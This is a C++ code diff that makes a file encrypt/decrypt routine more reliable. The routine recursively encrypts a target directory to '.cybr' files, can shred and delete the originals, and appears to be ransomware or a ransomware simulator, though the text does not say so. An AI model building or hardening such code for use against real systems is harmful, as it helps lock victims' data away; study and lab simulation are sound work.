@@ -71,10 +71,14 @@ namespace FileOps
      */
     void write_file(const fs::path &path, const std::string &data)
     {
-        std::ofstream file(path);
-        if (!file.is_open())
-            throw std::runtime_error("Cannot write to: " + path.string());
+        fs::path temp_path = path;
+        temp_path += ".tmp";
+        std::ofstream file(temp_path);
         file << data;
+        file.close();
+        if (!file)
+            throw std::runtime_error("Cannot write to: " + path.string());
+        fs::rename(temp_path, path);
     }
 
     /**
@@ -142,12 +146,13 @@ namespace FileOps
                 unsigned long long out_len;
 
                 // Stream encryption loop
-                while (in_file.good())
+                bool finished = false;
+                while (!finished)
                 {
                     in_file.read((char *)buffer_in.data(), CHUNK_SIZE);
                     std::streamsize bytes_read = in_file.gcount();
-                    if (bytes_read == 0)
-                        break;
+                    if (in_file.bad())
+                        throw std::runtime_error("Could not read the source file");
 
                     // Determine if this is the final chunk of the file
                     unsigned char tag = (in_file.peek() == EOF) ? crypto_secretstream_xchacha20poly1305_TAG_FINAL
@@ -161,10 +166,13 @@ namespace FileOps
                     }
 
                     out_file.write((char *)buffer_out.data(), out_len);
+                    finished = (tag == crypto_secretstream_xchacha20poly1305_TAG_FINAL);
                 }
 
                 in_file.close();
                 out_file.close();
+                if (!out_file)
+                    throw std::runtime_error("Could not write the encrypted file (disk full?)");
 
                 // Shred the original file header before deletion if configured
                 if (Config::REMOVE_ORIGINAL_FILES)
@@ -182,11 +190,14 @@ namespace FileOps
     /**
      * Processes all .cybr files recursively for decryption using 4MB chunks (libsodium secretstream).
      */
-    void process_decryption(const std::vector<unsigned char> &symkey)
+    bool process_decryption(const std::vector<unsigned char> &symkey, const std::string &only)
     {
         fs::path target(Config::TARGET_DIR);
         if (!fs::exists(target))
-            return;
+            return false;
+
+        size_t decrypted = 0;
+        size_t failed = 0;
 
         // Switched to recursive_directory_iterator to traverse into subfolders
         for (const auto &entry : fs::recursive_directory_iterator(target))
@@ -195,6 +206,17 @@ namespace FileOps
             if (!entry.is_regular_file() || entry.path().extension() != Config::FILE_EXTENSION)
                 continue;
 
+            // A single file was asked for: accept its name with or without the extension
+            if (!only.empty())
+            {
+                const fs::path relative = fs::relative(entry.path(), target);
+                fs::path plain = relative;
+                plain.replace_extension("");
+                if (relative != fs::path(only) && plain != fs::path(only))
+                    continue;
+            }
+
+            fs::path temp_path;
             try
             {
                 std::ifstream in_file(entry.path(), std::ios::binary);
@@ -223,7 +245,12 @@ namespace FileOps
 
                 fs::path out_path = entry.path();
                 out_path.replace_extension(""); // Remove .cybr
-                std::ofstream out_file(out_path, std::ios::binary);
+                // Decrypt into a temporary file, renamed only if everything checks out
+                if (fs::exists(out_path))
+                    throw std::runtime_error("A file with the decrypted name already exists");
+                temp_path = out_path;
+                temp_path += ".part";
+                std::ofstream out_file(temp_path, std::ios::binary);
                 if (!out_file.is_open())
                     throw std::runtime_error("Cannot create decrypted destination file");
 
@@ -231,7 +258,7 @@ namespace FileOps
                 std::vector<unsigned char> buffer_in(CHUNK_SIZE + crypto_secretstream_xchacha20poly1305_ABYTES);
                 std::vector<unsigned char> buffer_out(CHUNK_SIZE);
                 unsigned long long out_len;
-                unsigned char tag;
+                unsigned char tag = 0;
 
                 // Stream decryption loop
                 while (in_file.good())
@@ -257,14 +284,30 @@ namespace FileOps
 
                 in_file.close();
                 out_file.close();
+                if (tag != crypto_secretstream_xchacha20poly1305_TAG_FINAL)
+                    throw std::runtime_error("Encrypted file is truncated");
+                if (!out_file)
+                    throw std::runtime_error("Could not write the decrypted file (disk full?)");
 
+                fs::rename(temp_path, out_path);
                 fs::remove(entry.path());
+                ++decrypted;
                 std::cout << "[+] Decrypted: " << out_path.filename() << "\n";
             }
             catch (const std::exception &e)
             {
+                ++failed;
+                std::error_code ignored;
+                if (!temp_path.empty())
+                    fs::remove(temp_path, ignored);
                 std::cerr << "[-] Integrity error: " << entry.path().filename() << " (" << e.what() << ")\n";
             }
         }
+
+        if (decrypted == 0 && failed == 0)
+            std::cerr << "[-] No matching encrypted file found.\n";
+
+        // The key may only be destroyed if something was decrypted and nothing failed
+        return failed == 0 && decrypted > 0;
     }
-}
+}
